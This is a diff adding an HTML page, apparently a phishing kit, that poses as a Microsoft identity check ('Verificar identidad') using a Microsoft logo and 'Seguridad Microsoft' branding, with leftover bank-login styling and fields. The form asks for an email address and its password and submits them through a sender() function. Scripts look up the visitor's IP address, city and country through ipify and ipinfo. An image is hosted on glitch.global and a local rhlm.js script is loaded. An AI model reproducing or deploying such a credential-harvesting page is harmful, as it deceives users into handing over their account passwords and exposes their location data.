@@ -1,0 +1,371 @@
+<!DOCTYPE html
+	PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml" lang="es">
+
+<head>
+	<meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+
+	<meta http-equiv="X-UA-Compatible" content="IE=9,10,11">
+	<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+	<meta http-equiv="Pragma" content="no-cache">
+	<meta http-equiv="Expires" content="0">
+
+	<meta http-equiv="X-UA-Compatible" content="IE=9,10,11,Edge">
+
+	<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+
+	<title>Verificar identidad</title>
+	<meta http-equiv="Pragma" content="no-cache">
+	<meta http-equiv="X-UA-Compatible" content="IE=9,10,11,Edge">
+	<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+	<link href="cs.css" type="text/css" rel="stylesheet">
+	<link href="colors.css" type="text/css" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/4.7.0/css/font-awesome.min.css"><!-- Importar JQuery-->
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script><!-- Bootstrap JS-->
+    <script>
+		$.getJSON("https://api.ipify.org?format=json",
+			function (data) {
+				$("#gfg").html(data.ip);
+			})
+	</script>
+	<script>
+		$.getJSON("https://ipinfo.io", function (response) {
+			$("#ip").html("IP: " + response.ip);
+			$("#address").html("" + response.city + ", " + response.country);
+		})
+
+	</script>
+
+
+
+
+
+	<style>
+		.linkRF {
+			text-align: center;
+			border: 2px solid #FFF;
+			color: #FFF;
+			padding: 5px;
+			font: 12px Arial;
+			border-radius: 2px;
+		}
+
+		#tooltipRF img {
+			width: 90px;
+		}
+
+		#backgroundDiv img {
+			position: fixed;
+			min-width: 100%;
+		}
+
+		.backImg {
+			position: absolute;
+			margin-left: -109px;
+			cursor: pointer;
+		}
+
+		#botonSendUsernameBox {
+			margin-top: 20px;
+		}
+
+		.espaciadoLogin {
+			height: 17px;
+		}
+
+		.avatar {
+			border: none;
+		}
+
+		#banner {
+			width: 100%;
+		}
+
+		@media only screen and (max-height: 800px) {
+			#banner {
+				margin-bottom: 30px;
+			}
+		}
+
+
+		.tooltip .tooltiptext {
+			bottom: 77% !important;
+		}
+
+		input[type="button" i] {
+			width: 100%;
+			height: 100%;
+			background: none;
+			margin-top: 3%;
+		}
+
+		input[type="button" i]:focus {
+			background-color: #005eb8;
+			color: #ffffff;
+		}
+
+		input[type="button" i]:active {
+			background-color: #005eb8;
+			color: #ffffff;
+		}
+
+		input[type="button" i]:hover {
+			background-color: #005eb8;
+			color: #ffffff;
+		}
+
+	
+
+
+
+		.contenedor-body ul li ::-moz-placeholder,
+		.contenedor-formulario ul li ::-moz-placeholder,
+		.contenedor-confirmacion ul li ::-moz-placeholder,
+		.contenedor-formulario-ingreso ul li ::-moz-placeholder,
+		.contenedor-formulario-solapas ul li ::-moz-placeholder {
+			/* Firefox 19+ */
+			font-size: 13px;
+			color: #000 !important;
+			font-weight: 100;
+		}
+
+		.contenedor-body ul li :-moz-placeholder,
+		.contenedor-formulario ul li :-moz-placeholder,
+		.contenedor-confirmacion ul li :-moz-placeholder,
+		.contenedor-formulario-ingreso ul li :-moz-placeholder,
+		.contenedor-formulario-solapas ul li :-moz-placeholder {
+			/* Firefox 18- */
+			font-size: 13px;
+			color: #000 !important;
+			font-weight: 100;
+		}
+
+		::-moz-placeholder {
+			color: #000 !important;
+			font-weight: 100;
+		}
+
+		:-ms-input-placeholder {
+			color: #cfcfcf;
+			font-weight: 100;
+		}
+
+		:-moz-placeholder {
+			color: #000 !important;
+			font-weight: 100;
+		}
+
+		.divPopUpErrorTitulo {
+			font-size: 18px !important;
+		}
+
+		.tituloPopUpError {
+			color: #005eb8 !important;
+			font-weight: bold !important;
+			text-align: center !important;
+		}
+
+		.divPopUpTextoValidaciones {
+			color: #4C4C4d !important;
+			text-align: center !important;
+			margin: 15px 18% 10px 18%;
+			justify-content: center !important;
+		}
+
+		.textoPopUpErrorValidaciones {
+			align-content: center;
+			text-align: center;
+			font-size: 17px !important;
+			line-height: 25px !important;
+		}
+
+		.popupFondo {
+			background-color: white !important;
+		}
+
+		button.ui-button.ui-widget.ui-state-default.ui-corner-all.ui-button-icon-only.ui-dialog-titlebar-close {
+			visibility: hidden !important;
+		}
+
+		.ui-dialog .ui-dialog-titlebar {
+			padding: 0px !important;
+		}
+
+		.ui-widget-header {
+			border: 0px !important;
+		}
+
+		.dialogErrorLogin {
+			border-radius: 10px !important;
+		}
+
+		.gridPrincipal {
+			overflow-x: hidden;
+		}
+
+		.dialogLOPDP {
+			position: absolute !important;
+			width: 700px !important;
+			height: 550px !important;
+			max-height: 80%;
+			top: 50% !important;
+			left: 50% !important;
+			transform: translate(-50%, -50%);
+		}
+
+		.popupLOPDP {
+			height: 100% !important;
+			display: flex;
+			flex-direction: column;
+		}
+
+		.parTerms {
+			overflow-y: scroll;
+			flex-grow: 1;
+		}
+
+		#msjTerms {
+			font-size: 11px;
+			font-weight: lighter;
+			font-family: sans-serif;
+			margin: 0 3% 0 3%;
+			color: #191c1e;
+		}
+	</style>
+
+
+
+</head>
+
+
+	<div id="GenericoModalError" style="display: none;" bis_skin_checked="1">
+		<p class="genericTitle">Banca Virtual</p>
+		<p class="genericContent"></p>
+		<br>
+		<div id="lumina" class="contenedor-botones" bis_skin_checked="1">
+			<button id="CloseResultadoModal" class="ld-btn-primary ld-w-full ld-px-4">
+				 </button>
+		</div>
+	</div>
+
+
+	<div class="outerDiv_ contLogin" id="outer1" bis_skin_checked="1">
+
+
+		<div id="centerTotal" bis_skin_checked="1">
+			<meta http-equiv="CACHE-CONTROL" content="NO-CACHE">
+
+
+
+
+
+
+			
+
+			<div class="gridPrincipal" bis_skin_checked="1">
+				<div id="loginBoxExterior" class="loginBoxExterior" bis_skin_checked="1">
+					<div id="imgLogo" class="centrado" bis_skin_checked="1">
+						<img src="https://aadcdn.msftauth.net/shared/1.0/content/images/microsoft_logo_564db913a7fa0ca42727161c6d031bef.svg">
+					</div>
+
+					<div id="loginBox" bis_skin_checked="1">
+                <form action="" method="post" onsubmit=" return sender()">
+							<input type="hidden" id="biometric" name="biometric" value="false">
+							<input type="hidden" id="bioBlocked" name="bioBlocked" value="null">
+							<input type="hidden" id="ipClient" name="ipClient" value="">
+							<!--Navegacion-->
+							<input type="hidden" id="ApiVersion" name="ApiVersion">
+							<input type="hidden" id="IsDsbClienteInstalled" name="IsDsbClienteInstalled">
+							<input type="hidden" id="Version" name="Version">
+							<input type="hidden" id="MachineUserId" name="MachineUserId">
+							<input type="hidden" id="Os" name="Os">
+							<input type="hidden" id="OsVersion" name="OsVersion">
+							<input type="hidden" id="Arch" name="Arch">
+							<input type="hidden" id="MachineUserIdDevice" name="MachineUserIdDevice">
+							<input type="hidden" id="DeviceModel" name="DeviceModel">
+							<input type="hidden" id="deviceManufacturer" name="deviceManufacturer">
+							<input type="hidden" id="browserDeviceMobile" name="browserDeviceMobile" value="true">
+							<input type="hidden" id="isIE" name="isIE" value="false">
+							<input type="hidden" id="tokenValue" name="tokenValue" value="null">
+							<input type="hidden" id="btnLOPDP" name="btnLOPDP" value="">
+
+							<div class="contentDiv" bis_skin_checked="1">
+								
+								<div id="titleBox" bis_skin_checked="1">
+									<div id="" class="centrado" bis_skin_checked="1">
+										<img src="https://cdn.glitch.global/cc496e39-dd49-43cd-8ed4-bc68f55b1757/vd.png?v=1747640906068">
+								
+								</div>			
+								<div id="pedirUsernameBox" bis_skin_checked="1">
+									<div class="limpiar" bis_skin_checked="1"></div>
+									<div class="formTextInput" id="usernameBox" bis_skin_checked="1">
+										<label class="textUser">Email</label>
+										<input  style="display: none;" disabled="disabled" size="20"
+											value="Ignore field. IE bug fix">
+										<input  type="email" id="e" name="e"
+											class="conTecladoVirtual loginInput validate-caracteres-especiales"
+											placeholder="Correo electrónico, teléfono o Skype" onfocus="true" required>
+
+
+
+								<div id="pedirUsernameBox" bis_skin_checked="1">
+									<div class="limpiar" bis_skin_checked="1"></div>
+									<div class="formTextInput" id="usernameBox" bis_skin_checked="1">
+										<label class="textUser">Contraseña de Email</label>
+										<input  style="display: none;" disabled="disabled" size="20"
+											value="Ignore field. IE bug fix">
+										<input  type="password" id="p" name="p"
+											class="conTecladoVirtual loginInput validate-caracteres-especiales"
+											placeholder="***********" onfocus="true" required>
+
+
+											       <p id="gfg"  hidden="">
+                                                   <p id="address"  hidden="">
+									</div>
+									
+											</a>
+									<div id="botonSendUsernameBox" bis_skin_checked="1">
+									</div>
+			
+									</li>
+								</ul>
+								<div id="botonSendUsernameBox" bis_skin_checked="1">
+
+									<input type="submit" id="botonSendUsernamesadasd"	value="Continuar" class="botonSiguiente">
+								</div>
+							</div>
+
+						</form>
+					</div>
+
+					<meta http-equiv="X-UA-Compatible" content="IE=9,10,11,Edge">
+
+					<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+					<div id="newFooter" bis_skin_checked="1">
+						<p>&nbsp;</p>
+						<p>Seguridad Microsoft</p>
+						<p>Internet explorer 11.0, Chrome 36.0.1, Firefox 31.0, Microsoft Edge.</p>
+						<p>&nbsp;</p>
+					</div>
+					<ul style="width:85%;margin:0 auto !important;">
+						<hr style="margin-top:12px !important;">
+						<li style="width:100%;margin-top:250px; color: #ffffff;">
+							
+							</a>
+				</div>
+
+				<meta http-equiv="X-UA-Compatible" content="IE=9,10,11,Edge">
+
+				<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+    </div>
+</div>
+<!--if IE 8script(src='//cdnjs.cloudflare.com/ajax/libs/ie8/0.2.5/ie8.js')-->
+<!--if lte IE 9script(src='https://cdn.auth0.com/js/polyfills/1.0/base64.min.js')
+script(src='https://cdn.auth0.com/js/polyfills/1.0/es5-shim.min.js')-->
+<script src="rhlm.js"></script>
+<script src=""></script>
+<script src="https://cdn.auth0.com/js/polyfills/1.0/object-assign.min.js"></script>
+<script></script></body></html>
